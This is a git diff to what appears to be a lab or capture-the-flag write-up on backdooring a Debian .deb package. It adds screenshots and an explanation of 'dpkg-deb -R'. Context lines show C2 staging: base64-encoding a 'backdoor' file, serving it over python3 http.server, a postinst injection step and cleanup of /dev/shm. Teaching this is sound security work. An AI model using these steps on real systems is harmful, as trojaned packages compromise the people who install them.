@@ -49,6 +49,7 @@ On your C2 host, encode the payload from above so it traverses the network as te
 base64 backdoor > y.b
 python3 -m http.server 4000
 ```
+<img width="568" height="314" alt="image" src="https://github.com/user-attachments/assets/b7372382-e28f-493e-83e4-d044e6888911" />
 
 * Then this is the line that goes into postinst.
 ```
@@ -114,5 +115,11 @@ sudo rm /dev/shm/runrun
 # Submission: 
 <img width="791" height="109" alt="image" src="https://github.com/user-attachments/assets/91a3dbfd-a767-48c3-922c-80cae4a575d1" />
 
+
+Now we can unpack our .deb file
+dpkg-deb -R extracts a package into a plain directory tree with two parts. The DEBIAN/ directory holds the control files and maintainer scripts. Everything else (usr/, opt/, and so on) is the filesystem payload that installs onto the machine.
+
+
+https://github.com/user-attachments/assets/1ba5bc5f-d3ce-4318-8b82-579945f3a319
 
 
